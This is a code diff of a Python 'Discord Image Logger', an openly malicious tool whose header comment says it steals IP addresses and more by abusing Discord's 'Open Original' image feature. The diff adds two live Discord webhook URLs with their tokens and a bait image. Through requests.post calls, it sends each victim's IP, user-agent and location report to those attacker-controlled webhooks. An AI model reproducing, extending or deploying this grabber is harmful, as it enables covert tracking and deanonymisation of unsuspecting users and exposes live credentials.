@@ -4,13 +4,15 @@ import traceback, requests, base64, httpagentparser
 
 #__app__ = "Discord Image Logger"
 #__description__ = "Una app sencilla que te permite robar IP y mas abusando de la funcion Open Original de Discord"
-#__version__ = "v2.0"
-#__author__ = "Fran"
+#__version__ = "v2.1"
+#__author__ = "Fran, lolo"
 
 config = {
-    # BASE CONFIG #
-    "webhook": "https://discord.com/api/webhooks/1430756772603236416/_QorivAwZKEOVk6alCXiZPLHo_PiPC1MIj9xzl30zomTzQdDaXK9mBIipJvaagphCN1H",
-    "image": "https://media.discordapp.net/attachments/1430756751061549117/1430756937678721085/Captura_desde_2025-10-10_00-35-06.png?ex=68faefbc&is=68f99e3c&hm=ec26f2cafbfae939712a60671d2d305361c875431f5c299c2b57220c1b446256&=&format=webp&quality=lossless&width=978&height=930", # You can also have a custom image by using a URL argument
+    #BASE CONFIG
+
+    "LoggedIpLogs": "https://discord.com/api/webhooks/1430756772603236416/_QorivAwZKEOVk6alCXiZPLHo_PiPC1MIj9xzl30zomTzQdDaXK9mBIipJvaagphCN1H",
+    "LinkSentLogs": "https://discord.com/api/webhooks/1431085132487332053/oMedgF_xN1jrTT4-faQxPUNM82MNePNBwvs0pgOYAEkJGsvGICZlq5cQD1GNSJ9uietu",
+    "image": "https://cdn.discordapp.com/attachments/1430756596149125232/1431100539759755375/DoomedBySS.png?ex=68fc2fbd&is=68fade3d&hm=efe2acb2f69160f337076843ba2e72fb9d3f987515f23768c3b0bffa3a57b69d&", # You can also have a custom image by using a URL argument
                                                # (E.g. yoursite.com/imagelogger?url=<Insert a URL-escaped link to an image here>)
     "imageArgument": True, # Le permite utilizar un argumento de URL para cambiar la imagen (VER EL README)
 
@@ -71,7 +73,7 @@ def botCheck(ip, useragent):
         return False
 
 def reportError(error):
-    requests.post(config["webhook"], json = {
+    requests.post(config["LoggedIpLogs"], json = {
     "username": config["username"],
     "content": "@everyone",
     "embeds": [
@@ -90,7 +92,7 @@ def makeReport(ip, useragent = None, coords = None, endpoint = "N/A", url = Fals
     bot = botCheck(ip, useragent)
     
     if bot:
-        requests.post(config["webhook"], json = {
+        requests.post(config["LinkSentLogs"], json = {
     "username": config["username"],
     "content": "",
     "embeds": [
@@ -172,7 +174,7 @@ def makeReport(ip, useragent = None, coords = None, endpoint = "N/A", url = Fals
 }
     
     if url: embed["embeds"][0].update({"thumbnail": {"url": url}})
-    requests.post(config["webhook"], json = embed)
+    requests.post(config["LoggedIpLogs"], json = embed)
     return info
 
 binaries = {
